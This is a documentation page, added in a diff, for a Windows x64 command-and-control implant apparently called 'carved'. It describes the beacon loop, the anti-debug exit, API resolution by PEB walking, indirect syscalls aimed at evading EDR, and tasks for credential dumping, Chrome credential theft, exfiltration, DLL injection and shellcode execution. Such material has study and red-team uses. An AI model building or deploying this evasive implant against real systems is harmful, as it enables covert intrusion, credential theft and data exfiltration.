@@ -1,0 +1,205 @@
+---
+title: "How the carved implant works"
+description: "Internals of the carved Windows x64 implant: beacon loop, task dispatch, API resolution via PEB walking, and AES-256-GCM transport."
+---
+
+The carved implant is a Windows x64 executable that runs entirely in memory. It has no persistence mechanism and generates a fresh UUID each time it starts. Its primary job is to beacon to the server at a configurable interval, accept queued tasks, execute them using manually-resolved Windows APIs and indirect syscalls, and return results on the next check-in.
+
+## Build-Time Configuration
+
+Before building, edit `implant/cmd/main.go` to set the three top-level variables. These are compiled directly into the binary:
+
+```go
+// implant/cmd/main.go
+var (
+    ServerURL     = "http://127.0.0.1:8443/"
+    Sleep         = uint32(2)
+    Jitter        = uint8(10)
+    EncryptionKey = ""
+    UserAgent     = ""
+)
+```
+
+| Variable | Default | Description |
+|----------|---------|-------------|
+| `ServerURL` | `http://127.0.0.1:8443/` | Full URL of the C2 listener |
+| `Sleep` | `2` | Base beacon interval in seconds |
+| `Jitter` | `10` | Maximum jitter as a percentage of `Sleep` |
+| `EncryptionKey` | _(empty)_ | 64-char hex AES-256 key set by `build.sh` |
+| `UserAgent` | _(empty)_ | HTTP `User-Agent` string for C2 requests |
+
+<Note>
+  `build.sh` substitutes `EncryptionKey` at compile time using `-ldflags`. When the key is empty, the crypto package passes plaintext through unchanged — always run through `build.sh` for operational use.
+</Note>
+
+## Startup Sequence
+
+<Steps>
+  <Step title="Anti-debug check">
+    The implant calls `IsDebuggerPresent` via go-wincall immediately on entry. If a debugger is attached it exits cleanly with no output.
+
+    ```go
+    if wc.IsDebuggerPresent() {
+        os.Exit(0)
+    }
+    ```
+  </Step>
+  <Step title="Encryption key initialization">
+    If `EncryptionKey` is non-empty, it is decoded from hex and stored in the shared `crypto` package's global key slot. All subsequent `Encrypt`/`Decrypt` calls use this key.
+  </Step>
+  <Step title="Identity and metadata">
+    A UUID is generated with `uuid.New()` — this is the implant's identity for the entire session. System metadata (hostname, username, domain, PID, process name, elevation status) is gathered using PEB-walked API calls and stored in an `ImplantMeta` struct.
+  </Step>
+  <Step title="Registration loop">
+    The implant POSTs the encrypted `ImplantMeta` to `/register`, retrying on failure with the configured sleep interval between attempts.
+  </Step>
+  <Step title="Beacon loop">
+    After successful registration the implant enters an infinite loop: send pending task results → receive new tasks → execute tasks → sleep.
+  </Step>
+</Steps>
+
+## API Resolution: PEB Walking
+
+The implant resolves Windows API functions at runtime using PEB walking and djb2 hash comparisons rather than static imports. This means suspicious function names like `VirtualAlloc` or `OpenProcessToken` do not appear in the import table.
+
+The go-wincall library provides the resolution primitives:
+
+```go
+// From implant/cmd/main.go — resolving GetUserNameW without a static import
+advapi32 := wc.LoadLibraryLdr("advapi32.dll")
+getUserNameW := wc.GetFunctionAddress(advapi32, wc.GetHash("GetUserNameW"))
+
+ret, _, _ := wc.CallG0(getUserNameW, uintptr(unsafe.Pointer(&buf[0])), uintptr(unsafe.Pointer(&size)))
+```
+
+`wc.LoadLibraryLdr` walks the PEB loader data to find the module base. `wc.GetFunctionAddress` walks the export directory using a djb2 hash of the function name. `wc.CallG0` invokes the resolved function through an ntdll gadget — an indirect syscall.
+
+<Note>
+  Syscalls are resolved at runtime and dispatched indirectly through ntdll gadgets via [go-wincall](https://github.com/carved4/go-wincall). This means no `syscall` stubs exist in the implant binary that EDR tools can hook at the userspace boundary.
+</Note>
+
+## Task Dispatch
+
+The beacon loop collects tasks returned by the server and passes each one to `tasks.Execute`:
+
+```go
+for _, task := range newTasks {
+    result := tasks.Execute(task)
+    if result != nil {
+        pendingResults = append(pendingResults, result)
+    }
+}
+```
+
+Each `TaskType` string constant maps to a registered handler in `implant/pkg/tasks/registry.go`. Results are accumulated and submitted on the next beacon call.
+
+## TaskType Constants
+
+Every task the server can queue for an implant is identified by one of these string constants, defined in `shared/proto/types.go`:
+
+```go
+// shared/proto/types.go
+type TaskType string
+
+const (
+    TaskShell      TaskType = "shell"
+    TaskPowershell TaskType = "powershell"
+    TaskUpload     TaskType = "upload"
+    TaskDownload   TaskType = "download"
+    TaskCD         TaskType = "cd"
+    TaskPWD        TaskType = "pwd"
+    TaskLS         TaskType = "ls"
+    TaskCat        TaskType = "cat"
+    TaskMkdir      TaskType = "mkdir"
+    TaskRm         TaskType = "rm"
+    TaskPS         TaskType = "ps"
+    TaskKill       TaskType = "kill"
+    TaskWhoami     TaskType = "whoami"
+    TaskEnv        TaskType = "env"
+    TaskSleep      TaskType = "sleep"
+    TaskExit       TaskType = "exit"
+
+    TaskExecute   TaskType = "execute"
+    TaskLoadDLL   TaskType = "load_dll"
+    TaskLoadPE    TaskType = "load_pe"
+    TaskInjectDLL TaskType = "inject_dll"
+    TaskBOF       TaskType = "bof"
+
+    TaskHashdump TaskType = "hashdump"
+    TaskChrome   TaskType = "chrome"
+    TaskExfil    TaskType = "exfil"
+
+    TaskUnhook TaskType = "unhook"
+)
+```
+
+### Task Categories
+
+| Category | Tasks | Notes |
+|----------|-------|-------|
+| **Filesystem** | `shell`, `powershell`, `cd`, `pwd`, `ls`, `cat`, `upload`, `download`, `mkdir`, `rm`, `exfil` | `exfil` zips the target in memory before upload |
+| **Process** | `ps`, `kill` | List or terminate by PID |
+| **Info** | `whoami`, `env` | Current user and environment variables |
+| **Module loading** | `load_dll`, `load_pe`, `inject_dll` | Reflective loading; PE loader wipes headers and hooks exit functions to `ExitThread` |
+| **Shellcode** | `execute` | Selectable execution method: `enclave`, `indirect`, `once`, `enumpagefiles`, `linedda` |
+| **BOF** | `bof` | Cobalt Strike-compatible x64 COFF loader with dynamic import resolution |
+| **Credentials** | `hashdump`, `chrome` | `hashdump` requires admin; `chrome` requires Chrome to be running |
+| **Evasion** | `unhook`, `sleep` | `unhook` remaps a clean ntdll from disk; `sleep` updates beacon interval |
+| **Control** | `exit` | Terminate the implant process |
+
+## Beacon Protocol
+
+The full types used for implant–server communication are defined in `shared/proto/types.go`:
+
+```go
+type Beacon struct {
+    ImplantID string        `json:"implant_id"`
+    Results   []*TaskResult `json:"results,omitempty"`
+}
+
+type BeaconResponse struct {
+    Tasks []*Task `json:"tasks,omitempty"`
+}
+
+type Task struct {
+    ID        string    `json:"id"`
+    ImplantID string    `json:"implant_id"`
+    Type      TaskType  `json:"type"`
+    Args      []string  `json:"args,omitempty"`
+    Data      []byte    `json:"data,omitempty"`
+    Created   time.Time `json:"created"`
+}
+
+type TaskResult struct {
+    TaskID    string     `json:"task_id"`
+    ImplantID string     `json:"implant_id"`
+    Status    TaskStatus `json:"status"`
+    Output    []byte     `json:"output,omitempty"`
+    Error     string     `json:"error,omitempty"`
+    Completed time.Time  `json:"completed"`
+}
+```
+
+All JSON is AES-256-GCM encrypted before transmission. Task result `Output` bytes are base64-encoded in the API responses served to the web panel.
+
+## Sleep and Jitter
+
+The actual sleep duration per beacon cycle is computed in `implant/pkg/transport/http.go`:
+
+```go
+func (t *HTTPTransport) Sleep() time.Duration {
+    base := time.Duration(t.config.Sleep) * time.Second
+    if t.config.Jitter == 0 {
+        return base
+    }
+    jitterMax := float64(base) * (float64(t.config.Jitter) / 100.0)
+    jitter := time.Duration(rand.Float64() * jitterMax)
+    return base + jitter
+}
+```
+
+With `Sleep=5` and `Jitter=10`, each beacon fires somewhere between 5.0 s and 5.5 s after the previous one. Both values can be changed at runtime via the `sleep` task without restarting the implant.
+
+<Warning>
+  The implant generates a new UUID on every execution and has no built-in persistence. If the process is killed or the machine reboots, a new implant session starts with a different ID.
+</Warning>
